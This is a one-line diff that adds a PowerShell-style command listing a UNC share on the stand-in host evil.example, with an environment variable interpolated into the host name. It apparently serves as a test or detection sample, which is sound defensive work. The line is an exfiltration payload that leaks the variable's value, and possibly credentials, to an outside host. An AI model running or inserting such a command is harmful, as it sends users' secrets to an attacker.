@@ -1,0 +1,1 @@
+ls \\${env:Q}evil.example\share
